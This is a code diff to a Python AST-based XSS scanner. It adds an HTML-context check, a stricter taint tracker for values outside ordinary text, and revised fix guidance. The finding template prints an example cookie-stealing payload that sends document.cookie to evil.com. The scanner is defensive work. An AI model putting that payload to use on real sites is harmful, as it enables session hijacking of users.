@@ -1,6 +1,7 @@
 """XSS detection via AST analysis."""
 import ast
 import re
+from html.parser import HTMLParser
 from typing import Dict, List, Optional, Set
 from .base import (
     BaseAnalyzer,
@@ -25,6 +26,52 @@ HTML_TAG_PATTERN = re.compile(r"<[a-zA-Z][^>]*>")
 _RTS_KW_ARGS = frozenset(("source", "template_string", "template"))
 
 
+class _TextContext(HTMLParser):
+    """Only accept markers demonstrably inside ordinary HTML text."""
+    def __init__(self, marker):
+        super().__init__(convert_charrefs=False)
+        self.marker = marker
+        self.raw = []
+        self.count = 0
+
+    def handle_starttag(self, tag, attrs):
+        if tag in ("script", "style", "textarea", "title", "svg", "math", "iframe", "noscript", "xmp", "plaintext"):
+            self.raw.append(tag)
+
+    def handle_endtag(self, tag):
+        if self.raw and self.raw[-1] == tag:
+            self.raw.pop()
+
+    def handle_data(self, data):
+        if not self.raw:
+            self.count += data.count(self.marker)
+
+
+def _ordinary_text(parts):
+    marker = "WV_CONTEXT_HOLE_7E1"
+    if any(marker in part for part in parts):
+        return False
+    parser = _TextContext(marker)
+    try:
+        parser.feed(marker.join(parts))
+        parser.close()
+    except (ValueError, AssertionError):
+        return False
+    return parser.count == len(parts) - 1 and parser.count > 0
+
+
+def _fstring_text_only(node):
+    parts = [""]
+    for value in node.values:
+        if isinstance(value, ast.Constant) and isinstance(value.value, str):
+            parts[-1] += value.value
+        elif isinstance(value, ast.FormattedValue):
+            parts.append("")
+        else:
+            return False
+    return _ordinary_text(parts)
+
+
 def _make_finding(endpoint: str, file_path: str, line: int, code: str, variable: str, context: str) -> Finding:
     return Finding(
         vuln_type=VulnerabilityType.XSS,
@@ -39,12 +86,14 @@ def _make_finding(endpoint: str, file_path: str, line: int, code: str, variable:
             f"An attacker can inject '<script>document.location="
             f"\"http://evil.com/?c=\"+document.cookie</script>' to steal cookies."
         ),
-        fix_recommendation="Escape all user input before including in HTML.",
+        fix_recommendation="Use context-specific output encoding and validated URL schemes; avoid inserting untrusted data into script, style, or template source.",
+        rule_id="WV-XSS-HTML-CONSTRUCTION",
         fix_before=f'return f"<h1>{{{variable}}}</h1>"',
         fix_after=f'from markupsafe import escape\nreturn f"<h1>{{escape({variable})}}</h1>"',
         reference="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html",
         source="SAST",
         cwe="CWE-79",
+        subtype="server-html-construction",
     )
 
 
@@ -70,12 +119,14 @@ def analyze_parsed(
         return
 
     tracker = TaintTracker(parsed, assign_taint, safe_calls=frozenset(('int', 'float', 'escape', 'html_escape', 'html.escape', 'markupsafe.escape', 'django.utils.html.escape')))
+    strict_tracker = TaintTracker(parsed, safe_calls=frozenset(('int', 'float')))
     html_vars: Set[str] = set()
     events = parsed.events
     n = len(events)
     i = 0
     while i < n:
         tag, node, end_idx, extra = events[i]
+        strict_tracker.handle_event(i, tag, node, extra)
         if tag == _TAG_ASSIGN or tag == _TAG_ANNASSIGN:
             val = node.value
             const_val = extract_const_str(val, "")
@@ -91,7 +142,7 @@ def analyze_parsed(
         elif tag == _TAG_AUGASSIGN:
             if type(node.op) is ast.Add:
                 target_name = extract_var_name(node.target)
-                if target_name in html_vars and tracker.is_tainted(node.value) and type(node.value) is not ast.BinOp:
+                if target_name in html_vars and strict_tracker.is_tainted(node.value) and type(node.value) is not ast.BinOp:
                     var_name = extract_var_name(node.value) or "input"
                     findings.append(_make_finding(
                         endpoint, file_path, node.lineno, parsed.get_line_text(node.lineno),
@@ -108,13 +159,14 @@ def analyze_parsed(
             if const_parts and HTML_TAG_PATTERN.search(
                 const_parts[0] if len(const_parts) == 1 else "".join(const_parts)
             ):
+                active_tracker = tracker if _fstring_text_only(node) else strict_tracker
                 has_taint = False
                 culprit_var = ""
                 for value in node.values:
                     if type(value) is ast.FormattedValue:
                         var_name = extract_var_name(value.value)
-                        if tracker.is_tainted(value.value) or (
-                            var_name and tracker.is_name_tainted(var_name)
+                        if active_tracker.is_tainted(value.value) or (
+                            var_name and active_tracker.is_name_tainted(var_name)
                         ):
                             has_taint = True
                             culprit_var = var_name or culprit_var
@@ -128,9 +180,9 @@ def analyze_parsed(
             if op_t is ast.Add:
                 full_string = reconstruct_binop_string(node, "")
                 if HTML_TAG_PATTERN.search(full_string):
-                    active_args = tracker.active_func_args
+                    active_args = strict_tracker.active_func_args
                     tainted_node = find_tainted_binop_child(
-                        parsed, node, tracker.tainted_vars, tracker.safe_vars, active_args, tracker.safe_calls
+                        parsed, node, strict_tracker.tainted_vars, strict_tracker.safe_vars, active_args, strict_tracker.safe_calls
                     )
                     if tainted_node is not None:
                         var_name = extract_var_name(tainted_node) or "input"
@@ -142,7 +194,7 @@ def analyze_parsed(
                         continue
             elif op_t is ast.Mod:
                 left_str = extract_const_str(node.left, "")
-                if left_str is not None and HTML_TAG_PATTERN.search(left_str) and tracker.is_tainted(node.right):
+                if left_str is not None and HTML_TAG_PATTERN.search(left_str) and strict_tracker.is_tainted(node.right):
                     var_name = extract_var_name(node.right) or "input"
                     findings.append(_make_finding(
                         endpoint, file_path, node.lineno, parsed.get_line_text(node.lineno),
@@ -157,7 +209,7 @@ def analyze_parsed(
                 if fmt_str is not None and HTML_TAG_PATTERN.search(fmt_str):
                     flagged = False
                     for arg in node.args:
-                        if tracker.is_tainted(arg):
+                        if strict_tracker.is_tainted(arg):
                             var_name = extract_var_name(arg) or "input"
                             findings.append(_make_finding(
                                 endpoint, file_path, node.lineno, parsed.get_line_text(node.lineno),
@@ -169,7 +221,7 @@ def analyze_parsed(
                         i = end_idx
                         continue
                     for kw in node.keywords:
-                        if tracker.is_tainted(kw.value):
+                        if strict_tracker.is_tainted(kw.value):
                             var_name = kw.arg or "input"
                             findings.append(_make_finding(
                                 endpoint, file_path, node.lineno, parsed.get_line_text(node.lineno),
@@ -184,14 +236,14 @@ def analyze_parsed(
                 arg = extract_call_arg(node, _RTS_KW_ARGS)
                 if arg is not None:
                     flagged_rts = False
-                    if tracker.is_tainted(arg):
+                    if strict_tracker.is_tainted(arg):
                         var_name = extract_var_name(arg) or "input"
                         findings.append(_make_finding(
                             endpoint, file_path, node.lineno, parsed.get_line_text(node.lineno),
                             var_name, "render_template_string with user input"
                         ))
                         flagged_rts = True
-                    elif type(arg) is ast.Name and tracker.is_name_tainted(arg.id):
+                    elif type(arg) is ast.Name and strict_tracker.is_name_tainted(arg.id):
                         findings.append(_make_finding(
                             endpoint, file_path, node.lineno, parsed.get_line_text(node.lineno),
                             arg.id, "render_template_string with user input variable"
@@ -201,7 +253,7 @@ def analyze_parsed(
                         for value in arg.values:
                             if type(value) is ast.FormattedValue:
                                 var_name = extract_var_name(value.value)
-                                if var_name and tracker.is_name_tainted(var_name):
+                                if var_name and strict_tracker.is_name_tainted(var_name):
                                     findings.append(_make_finding(
                                         endpoint, file_path, node.lineno, parsed.get_line_text(node.lineno),
                                         var_name, "render_template_string with user input in f-string"
